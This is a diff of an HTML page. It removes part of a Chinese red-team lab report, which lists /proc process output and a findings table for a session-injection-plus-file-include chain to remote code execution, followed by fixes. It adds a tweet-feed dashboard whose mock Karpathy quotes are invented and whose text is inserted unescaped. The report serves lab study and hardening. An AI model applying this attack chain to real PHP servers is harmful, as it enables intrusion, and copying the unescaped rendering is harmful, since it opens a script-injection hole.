+                       class="w-full bg-gray-900 border border-cyber-border text-sm rounded-lg focus:ring-cyber-primary focus:border-cyber-primary block pl-10 p-2.5 text-white placeholder-gray-500 transition-colors">
+            </div>
+        </div>
+    </header>
 
-<span class="code-comment"># 發送注入並執行...</span>
-</pre>
+    <!-- 主要內容區 -->
+    <main class="max-w-5xl mx-auto px-4 py-8">
+        
+        <div class="flex justify-between items-center mb-6">
+            <h2 class="text-lg font-semibold text-cyber-highlight">
+                <i class="fa-solid fa-satellite-dish mr-2 text-cyber-primary"></i>最新攔截情資
+            </h2>
+            <span id="statusBadge" class="px-3 py-1 text-xs rounded-full bg-yellow-500/20 text-yellow-400 border border-yellow-500/30">
+                <i class="fa-solid fa-circle-notch fa-spin mr-1"></i> 載入中...
+            </span>
+        </div>
 
-<div class="code-title">/proc 深度探測結果擷取</div>
-<div class="code-out">========== PID: 1 ==========
-[CMD] /usr/bin/python3 /usr/bin/supervisord -n -c /etc/supervisor/supervisord.conf
-[ENV] HOSTNAME=php2shell-lab-container
-PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin
+        <!-- 推文卡片列表 -->
+        <div id="feedContainer" class="space-y-4">
+            <!-- 卡片會由 JS 動態生成於此 -->
+        </div>
 
-========== PID: 7 ==========
-[CMD] php-fpm: master process (/etc/php/8.3/fpm/php-fpm.conf)
+    </main>
 
-========== PID: 8 ==========
-[CMD] nginx: master process /usr/sbin/nginx -g daemon off;
-</div>
+    <script>
+        // DOM 元素
+        const feedContainer = document.getElementById('feedContainer');
+        const searchInput = document.getElementById('searchInput');
+        const statusBadge = document.getElementById('statusBadge');
+        
+        // 存放原始資料
+        let allTweets = [];
 
-<p><strong>後滲透結論：</strong>透過直讀 <code>/proc</code> 成功辨識容器內部為 Supervisor 託管結構（PID 1 為 <code>supervisord</code>），並完整列舉 PHP-FPM 與 Nginx 行程。此技巧證實即使伺服器管理者移除作業系統工具，亦無法阻止具備 PHP 檔案讀取權限的攻擊者進行深度容器內省。</p>
-</section>
+        // 初始化
+        async function init() {
+            try {
+                // 嘗試讀取本地 JSON 檔 (由 Python 腳本產生)
+                const response = await fetch('karpathy_intelligence.json');
+                if (!response.ok) throw new Error('File not found');
+                
+                allTweets = await response.json();
+                updateStatus('上線中 (即時資料)', 'success');
+            } catch (error) {
+                console.warn("無法讀取 karpathy_intelligence.json，載入展示用 Mock 資料", error);
+                // 備用展示資料 (當 JSON 還沒產生時，讓畫面有東西可看)
+                allTweets = getMockData();
+                updateStatus('展示模式 (Mock Data)', 'warning');
+            }
+            
+            renderFeed(allTweets);
+        }
 
-<section id="matrix"><span class="section-no">07 / FINDINGS MATRIX</span><h2>弱點發現總表</h2>
-<div class="table-wrap"><table><thead><tr><th scope="col">編號／項目</th><th scope="col">嚴重度</th><th scope="col">驗證狀態</th><th scope="col">核心影響與利用結果</th></tr></thead><tbody>
-<tr><td>F-01　PHP Heap UAF 風險<br><small>CVE-2026-109618 / 109619</small></td><td><span class="severity critical">Critical</span></td><td class="status">版本已確認（PHP 8.3.35）</td><td>目標底層版本具備已知記憶體安全弱點；未在本次利用中直接發動 OOM 攻擊。</td></tr>
-<tr><td>F-02　Session 上傳進度未停用</td><td><span class="severity high">High</span></td><td style="color:var(--green)">已實測驗證（100% 成功）</td><td><code>session.upload_progress.enabled</code> 允許攻擊者在 Session 檔寫入惡意 PHP 代碼。</td></tr>
-<tr><td>F-03　Session 嚴格模式關閉</td><td><span class="severity high">High</span></td><td style="color:var(--green)">已實測驗證（100% 成功）</td><td><code>use_strict_mode = 0</code> 允許攻擊者完全自訂並預測 Session 檔案名稱。</td></tr>
-<tr><td>F-04　view.php 本地檔案包含</td><td><span class="severity critical">Critical</span></td><td style="color:var(--green)">已實測驗證（100% 成功）</td><td>未過濾輸入直接 include 惡意 Session 檔，將暫存文字升級為 RCE，取得系統 Flag。</td></tr>
-<tr><td>F-05　機敏資訊寫死於原始碼</td><td><span class="severity medium">Medium</span></td><td style="color:var(--green)">已實測驗證（100% 成功）</td><td><code>check_flag.php</code> 硬編碼旗標，取得原始碼即可知悉關鍵驗證資訊。</td></tr>
-</tbody></table></div>
-</section>
+        // 渲染列表
+        function renderFeed(tweets) {
+            feedContainer.innerHTML = '';
+            
+            if (tweets.length === 0) {
+                feedContainer.innerHTML = `
+                    <div class="text-center py-12 bg-cyber-card rounded-xl border border-cyber-border">
+                        <i class="fa-solid fa-ghost text-4xl text-gray-600 mb-3"></i>
+                        <p class="text-gray-500">沒有符合的情資</p>
+                    </div>`;
+                return;
+            }
 
-<section id="fix"><span class="section-no">08 / REMEDIATION</span><h2>修補與安全加固建議</h2>
-<div class="repair"><h3>1. 升級 PHP 核心版本（根本解決記憶體安全問題）</h3>
-<p>盡速將 PHP 升級至官方安全更新版本（PHP <strong>8.3.36</strong>、8.2.35 或 8.4.27 以上），修補 <code>multipart/form-data</code> 處理時的 Heap Use-After-Free 弱點，消除底層記憶體損毀風險。</p></div>
+            tweets.forEach(tweet => {
+                // 簡單格式化時間
+                const dateObj = new Date(tweet.created_at);
+                const dateStr = isNaN(dateObj) ? tweet.created_at : dateObj.toLocaleString('zh-TW', {
+                    month: 'short', day: 'numeric', hour: '2-digit', minute: '2-digit'
+                });
 
-<div class="repair"><h3>2. 強化 Session 安全組態（消除 Session 注入通道）</h3>
-<p>在 <code>php.ini</code> 中修改組態設定，阻斷透過上傳進度與偽造 ID 寫入惡意檔案：</p>
-<pre class="config">; 1. 若無即時上傳進度條需求，直接停用該功能（強烈建議）
-session.upload_progress.enabled = Off
+                // 將換行符號轉為 <br>
+                const formattedText = tweet.text.replace(/\n/g, '<br>');
 
-; 2. 啟用 Session 嚴格模式，強制拒絕未經伺服器初始化的自訂 Session ID
-session.use_strict_mode = On
+                const card = document.createElement('div');
+                card.className = "bg-cyber-card border border-cyber-border rounded-xl p-5 hover:border-cyber-primary/50 transition-colors shadow-lg";
+                card.innerHTML = `
+                    <div class="flex justify-between items-start mb-3">
+                        <div class="flex items-center gap-2">
+                            <div class="w-8 h-8 rounded-full bg-gray-700 flex items-center justify-center overflow-hidden">
+                                <img src="https://pbs.twimg.com/profile_images/1296667294148382721/9Pr6XrPB_normal.jpg" alt="Avatar" class="w-full h-full object-cover">
+                            </div>
+                            <div>
+                                <div class="font-bold text-cyber-highlight text-sm">Andrej Karpathy</div>
+                                <div class="text-xs text-gray-500">@karpathy</div>
+                            </div>
+                        </div>
+                        <div class="text-xs text-gray-500 flex items-center gap-1">
+                            <i class="fa-regular fa-clock"></i> ${dateStr}
+                        </div>
+                    </div>
+                    
+                    <div class="tweet-text text-sm md:text-base text-gray-300 leading-relaxed mb-4">
+                        ${formattedText}
+                    </div>
+                    
+                    <div class="flex items-center justify-between border-t border-cyber-border pt-3">
+                        <div class="flex gap-4 text-xs text-gray-400">
+                            <span class="hover:text-green-400 transition-colors cursor-help" title="Retweets">
+                                <i class="fa-solid fa-retweet mr-1"></i> ${formatNumber(tweet.retweet_count)}
+                            </span>
+                            <span class="hover:text-red-400 transition-colors cursor-help" title="Likes">
+                                <i class="fa-regular fa-heart mr-1"></i> ${formatNumber(tweet.like_count)}
+                            </span>
+                        </div>
+                        <a href="${tweet.url || \`https://twitter.com/karpathy/status/\${tweet.id}\`}" target="_blank" 
+                           class="text-xs text-cyber-primary hover:text-white transition-colors bg-cyber-primary/10 px-3 py-1.5 rounded-full border border-cyber-primary/30 hover:bg-cyber-primary/30">
+                            <i class="fa-solid fa-arrow-up-right-from-square mr-1"></i> 查看原文
+                        </a>
+                    </div>
+                `;
+                feedContainer.appendChild(card);
+            });
+        }
 
-; 3. 限制 Session ID 僅能來自 Cookie，阻斷 URL 傳遞
-session.use_only_cookies = On
+        // 搜尋監聽
+        searchInput.addEventListener('input', (e) => {
+            const keyword = e.target.value.toLowerCase();
+            const filtered = allTweets.filter(t => t.text.toLowerCase().includes(keyword));
+            renderFeed(filtered);
+        });
 
-; 4. 設定 Cookie 安全標頭
-session.cookie_httponly = On
-session.cookie_samesite = Lax
-</pre></div>
+        // 工具函數：狀態標籤更新
+        function updateStatus(text, type) {
+            if (type === 'success') {
+                statusBadge.className = "px-3 py-1 text-xs rounded-full bg-green-500/10 text-green-400 border border-green-500/30";
+                statusBadge.innerHTML = `<i class="fa-solid fa-check-circle mr-1"></i> ${text}`;
+            } else {
+                statusBadge.className = "px-3 py-1 text-xs rounded-full bg-yellow-500/10 text-yellow-400 border border-yellow-500/30";
+                statusBadge.innerHTML = `<i class="fa-solid fa-triangle-exclamation mr-1"></i> ${text}`;
+            }
+        }
 
-<div class="repair"><h3>3. 修復 view.php 檔案包含邏輯（防禦縱深）</h3>
-<p>禁止將客戶端參數直接傳入 <code>include()</code> 或 <code>require()</code>。改採伺服器端白名單映射：</p>
-<pre class="config">&lt;?php
-// 安全實作範例：白名單字典映射
-$allowed_pages = [
-    'home'  => 'templates/home.php',
-    'about' => 'templates/about.php',
-];
+        // 工具函數：數字格式化 (例如 1200 -> 1.2K)
+        function formatNumber(num) {
+            if (!num) return 0;
+            if (num >= 1000000) return (num / 1000000).toFixed(1) + 'M';
+            if (num >= 1000) return (num / 1000).toFixed(1) + 'K';
+            return num;
+        }
 
-$page = $_GET['page'] ?? 'home';
+        // 提供展示用假資料 (如果沒有 JSON 檔)
+        function getMockData() {
+            return [
+                {
+                    id: "mock1",
+                    created_at: new Date().toISOString(),
+                    text: "Programming is changing rapidly. The era of writing code line by line is ending. We are moving into 'vibe coding', where humans define the constraints, write prompts, and let LLM Swarms handle the implementation details. 🌊🤖\\n\\nIf you're not using agents yet, you're missing out.",
+                    url: "https://x.com/karpathy",
+                    retweet_count: 1245,
+                    like_count: 8540
+                },
+                {
+                    id: "mock2",
+                    created_at: new Date(Date.now() - 86400000).toISOString(),
+                    text: "Building @EurekaLabsAI. We are trying to figure out what AI-native education looks like. It's not just a chatbot wrapped around a textbook. It's about highly personalized, infinitely patient teachers for everyone.",
+                    url: "https://x.com/karpathy",
+                    retweet_count: 890,
+                    like_count: 5120
+                },
+                {
+                    id: "mock3",
+                    created_at: new Date(Date.now() - 172800000).toISOString(),
+                    text: "A lot of my token throughput these days has shifted from generating code to knowledge synthesis. I use LLMs to continuously reshape and organize my personal notes.",
+                    url: "https://x.com/karpathy",
+                    retweet_count: 3210,
+                    like_count: 15400
+                }
+            ];
+        }
 
-if (array_key_exists($page, $allowed_pages)) {
-    include($allowed_pages[$page]);
-} else {
-    http_response_code(404);
-    echo "找不到指定頁面";
-}
-?&gt;
-</pre></div>
-</section>
-
-<section id="conclusion"><span class="section-no">09 / CONCLUSION</span><h2>結論與學習重點</h2>
-<p>本次 PHP2Shell Lab 完整展示了現代 Web 安全中最典型的「缺陷連鎖（Vulnerability Chaining）」：個別看似次要的組態弱點（未關閉上傳進度、未開啟 Session 嚴格模式），一旦與應用層缺乏過濾的檔案包含（LFI）結合，就能在不需暴力破解或高度複雜記憶體堆疊佈局的情況下，達成危害度極高的遠端程式碼執行（RCE）。</p>
-
-<div class="note evidence">
-<strong>學完這份報告，可以帶走的三大核心安全思維：</strong>
-<ol>
-<li><strong>資料與程式碼必須嚴格分離：</strong>使用者能間接或直接影響的內容（如 Session 儲存的表單進度），絕不能流入具備程式執行語意的排程或包含通道中。</li>
-<li><strong>單一弱點不可怕，組合連鎖才致命：</strong>防禦縱深（Defense in Depth）的真諦在於切斷任何一個環節（停用 Upload Progress、開啟 Strict Mode 或白名單包含），攻擊鏈就會立即瓦解。</li>
-<li><strong>版本更新與安全組態缺一不可：</strong>修補核心漏洞的同時，必須同步收斂不需要的系統功能；移除指令列工具無法替代權限隔離。</li>
-</ol>
-</div>
-
-<details><summary>官方權威參考資料與 CVE 依據</summary>
-<ol class="sources">
-<li><a href="https://github.com/php/php-src/security/advisories/GHSA-w8hw-w9fx-j79w" target="_blank" rel="noopener">PHP 安全公告：CVE-2026-109618 — RCE via OOM corruption</a></li>
-<li><a href="https://github.com/php/php-src/security/advisories/GHSA-6wmf-4rv5-p3rp" target="_blank" rel="noopener">PHP 安全公告：CVE-2026-109619 — RCE via stale global state</a></li>
-<li><a href="https://www.php.net/ChangeLog-8.php" target="_blank" rel="noopener">PHP 8.3 Release Notes &amp; ChangeLog</a></li>
-<li><a href="https://www.php.net/manual/en/session.upload-progress.php" target="_blank" rel="noopener">PHP 官方手冊：Session Upload Progress</a></li>
-<li><a href="https://docs.kernel.org/filesystems/proc.html" target="_blank" rel="noopener">Linux 核心文件：The /proc Filesystem</a></li>
-</ol>
-</details>
-</section>
-
-<section id="appendix"><span class="section-no">10 / APPENDIX</span><h2>附錄：執行環境安全與受控沙箱工程驗證（Run 42）</h2>
-<p class="lead">依據審計規範，本次安全評估與構建流程在全新獨立目錄 <code>run-agy-20261108-42/</code> 中完成全量驗收，徹底落實受控沙箱隔離與資源凍結規範：</p>
-
-<div class="table-wrap"><table><thead><tr><th scope="col">修正代號</th><th scope="col">糾正項目與歷史問題</th><th scope="col">工程實測解法與留證結果</th></tr></thead><tbody>
-<tr><td><strong>RV41-01</strong></td><td>落實 A 路徑原規格<br><small>歷史放寬至 8 CPU / 2560 MiB</small></td><td>回歸獨立 Task 預算；Vite Build 中透過 <code>UV_THREADPOOL_SIZE=1</code>、<code>GOMAXPROCS=1</code> 及 V8 編譯緒壓制參數（<code>--no-concurrent-recompilation</code> 等），成功將峰值 CPU 壓制於 <strong>1.804 Cores</strong>（上限 2.0 Cores），峰值 RSS 為 <strong>1.914 GiB</strong>（上限 2.0 GiB），執行時間 16.27 秒。</td></tr>
-<tr><td><strong>RV41-02</strong></td><td>安全唯讀來源副本（source_replica）與原件 Canary 阻斷</td><td>Seatbelt Profile 徹底移除原 Repo 放行；部署 <code>synthetic_canary.log</code>，受測行程讀取原 Repo 遭 OS Seatbelt 阻斷（<strong>Errno 1 EPERM</strong>），而讀取受控來源副本正常成功。</td></tr>
-<tr><td><strong>RV41-03</strong></td><td>Chrome 原生沙箱受控診斷</td><td>保留 Chrome 原生 OS 沙箱，捕捉實際 DevTools Protocol 錯誤並精準分類為 <code>BLOCKED_BROWSER_LAUNCH_TARGET_CLOSED</code>，不再做未經證實之內核斷言。</td></tr>
-<tr><td><strong>RV41-04</strong></td><td>產物清冊工作目錄寫出與 100% 帳本轉移</td><td>建置清冊直接寫入受控工作目錄，由 Coordinator 經 GlobalQuotaLedger 轉入交付目錄；完整收錄 728 份建置產物，維持 <strong>0 sourcemap 洩漏</strong> 與 <strong>0 密鑰洩漏</strong>。</td></tr>
-</tbody></table></div>
-
-<p class="caption">留證清冊包含：task-budgets-and-limits.json、controlled-replica-access-audit.json、isolated-build-audit.json 與 ledger-audit.json（46 份交付 100% CLEAN）。</p>
-</section>
-
-</main></div>
-<footer class="footer">
-<span>PHP2SHELL LAB / RED TEAM ASSESSMENT REPORT</span>
-<span>TARGET: lab.feifei.tw:8101 · FLAG CONFIRMED · 2026-11-08</span>
-</footer>
-</div>
-
-<script type="module">
-const status = document.getElementById("diagram-status");
-try {
-  const { default: mermaid } = await import("https://cdn.jsdelivr.net/npm/mermaid@11.12.0/dist/mermaid.esm.min.mjs");
-  mermaid.initialize({
-    startOnLoad: false,
-    securityLevel: "strict",
-    theme: "dark",
-    fontFamily: "PingFang TC, Microsoft JhengHei, sans-serif",
-    themeVariables: {
-      primaryColor: "#251d2a",
-      primaryTextColor: "#e5e8ef",
-      primaryBorderColor: "#9d5164",
-      lineColor: "#b6c0d2",
-      actorBkg: "#202531",
-      actorBorder: "#69788d",
-      actorTextColor: "#e5e8ef",
-      signalColor: "#c7d0df",
-      signalTextColor: "#e5e8ef",
-      noteBkgColor: "#2d2730",
-      noteTextColor: "#f1d7de",
-      noteBorderColor: "#79505f"
-    },
-    sequence: { useMaxWidth: true, wrap: true, actorMargin: 30, width: 140 }
-  });
-  await mermaid.run({ querySelector: ".mermaid" });
-} catch (e) {
-  console.warn("Mermaid load failed", e);
-}
-</script>
-
-<script>
-try {
-  const bar = document.getElementById("scroll-progress");
-  const onScroll = () => {
-    const h = document.documentElement;
-    const max = h.scrollHeight - h.clientHeight;
-    bar.style.width = (max > 0 ? (h.scrollTop / max) * 100 : 0) + "%";
-  };
-  document.addEventListener("scroll", onScroll, { passive: true });
-  onScroll();
-
-  const sections = Array.from(document.querySelectorAll("main section[id]"));
-  const links = Array.from(document.querySelectorAll(".toc a"));
-  const activate = (id) => links.forEach((a) => a.classList.toggle("active", a.getAttribute("href") === "#" + id));
-
-  if ("IntersectionObserver" in window) {
-    const revealObs = new IntersectionObserver((entries) => {
-      entries.forEach((e) => {
-        if (e.isIntersecting) { e.target.classList.add("is-visible"); revealObs.unobserve(e.target); }
-      });
-    }, { threshold: 0.1 });
-    sections.forEach((s) => { s.classList.add("reveal"); revealObs.observe(s); });
-
-    const tocObs = new IntersectionObserver((entries) => {
-      entries.forEach((e) => { if (e.isIntersecting) activate(e.target.id); });
-    }, { rootMargin: "-35% 0px -55% 0px" });
-    sections.forEach((s) => tocObs.observe(s));
-  } else {
-    sections.forEach((s) => s.classList.add("is-visible"));
-  }
-} catch (_) {}
-</script>
+        // 啟動
+        init();
+    </script>
 </body>
 </html>
